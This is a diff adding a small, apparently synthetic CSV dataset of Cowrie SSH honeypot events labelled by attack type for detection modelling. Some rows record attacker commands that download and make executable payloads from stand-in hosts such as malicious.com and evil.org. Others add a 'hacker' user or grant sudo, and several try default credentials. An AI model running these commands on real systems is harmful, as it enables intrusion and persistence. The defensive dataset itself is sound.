@@ -1,0 +1,21 @@
+timestamp,eventid,src_ip,src_port,dst_port,session,username,password,input,command,hour,day_of_week,is_weekend,input_length,message_length,src_ip_encoded,username_encoded,eventid_encoded,has_input,has_command,is_root_user,is_common_user,src_port_category,dst_port_category,attack_type
+2024-01-16T08:00:00,cowrie.login.failed,192.168.1.10,50001,22,session_bf_1001,root,123456,,,8,1,0,0,0,10,1,0,0,0,1,0,dynamic,system,brute_force
+2024-01-16T08:01:00,cowrie.login.failed,192.168.1.10,50002,22,session_bf_1002,admin,password,,,8,1,0,0,0,10,2,0,0,0,0,1,dynamic,system,brute_force
+2024-01-16T08:02:00,cowrie.login.failed,10.0.0.15,50003,22,session_bf_1003,user,admin,,,8,1,0,0,0,15,3,0,0,0,0,1,dynamic,system,brute_force
+2024-01-16T09:00:00,cowrie.command.input,203.0.113.20,51001,22,session_rec_2001,root,,ls -la,ls,9,1,0,7,7,20,1,1,1,1,1,0,dynamic,system,reconnaissance
+2024-01-16T09:01:00,cowrie.command.input,203.0.113.20,51002,22,session_rec_2001,root,,ps aux,ps,9,1,0,6,6,20,1,1,1,1,1,0,dynamic,system,reconnaissance
+2024-01-16T09:02:00,cowrie.command.input,198.51.100.25,51003,22,session_rec_2002,root,,uname -a,uname,9,1,0,9,9,25,1,1,1,1,1,0,dynamic,system,reconnaissance
+2024-01-16T10:00:00,cowrie.command.input,185.159.128.30,52001,22,session_mal_3001,root,,wget http://malicious.com/payload.sh,wget,10,1,0,41,41,30,1,1,1,1,1,0,dynamic,system,malware_injection
+2024-01-16T10:01:00,cowrie.command.input,185.159.128.30,52002,22,session_mal_3001,root,,chmod +x payload.sh,chmod,10,1,0,18,18,30,1,1,1,1,1,0,dynamic,system,malware_injection
+2024-01-16T10:02:00,cowrie.command.input,45.95.147.35,52003,22,session_mal_3002,root,,curl -o /tmp/backdoor http://evil.org/script.elf,curl,10,1,0,52,52,35,1,1,1,1,1,0,dynamic,system,malware_injection
+2024-01-16T11:00:00,cowrie.command.input,91.240.118.40,53001,22,session_priv_4001,root,,sudo su -,sudo,11,1,0,9,9,40,1,1,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-16T11:01:00,cowrie.command.input,91.240.118.40,53002,22,session_priv_4001,root,,passwd root,passwd,11,1,0,11,11,40,1,1,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-16T11:02:00,cowrie.command.input,193.142.146.45,53003,22,session_priv_4002,root,,useradd hacker,useradd,11,1,0,12,12,45,1,1,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-16T12:00:00,cowrie.session.connect,192.168.1.50,54001,22,normal_5001,,,,,,12,1,0,0,0,50,0,2,0,0,0,0,dynamic,system,normal
+2024-01-16T12:01:00,cowrie.session.connect,10.1.1.25,54002,22,normal_5002,,,,,,12,1,0,0,0,25,0,2,0,0,0,0,dynamic,system,normal
+2024-01-16T12:02:00,cowrie.session.connect,192.168.1.75,54003,22,normal_5003,,,,,,12,1,0,0,0,75,0,2,0,0,0,0,dynamic,system,normal
+2024-01-16T13:00:00,cowrie.login.failed,192.168.1.11,50004,22,session_bf_1004,test,12345,,,13,1,0,0,0,11,4,0,0,0,0,1,dynamic,system,brute_force
+2024-01-16T14:00:00,cowrie.command.input,203.0.113.21,51004,22,session_rec_2003,root,,whoami,whoami,14,1,0,6,6,21,1,1,1,1,1,0,dynamic,system,reconnaissance
+2024-01-16T15:00:00,cowrie.command.input,185.159.128.31,52004,22,session_mal_3003,root,,wget http://45.95.147.1/malware.sh && chmod +x malware.sh,wget,15,1,0,52,52,31,1,1,1,1,1,0,dynamic,system,malware_injection
+2024-01-16T16:00:00,cowrie.command.input,91.240.118.41,53004,22,session_priv_4003,root,,usermod -aG sudo admin,usermod,16,1,0,24,24,41,1,1,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-16T17:00:00,cowrie.session.connect,10.1.1.30,54004,22,normal_5004,,,,,,17,1,0,0,0,30,0,2,0,0,0,0,dynamic,system,normal
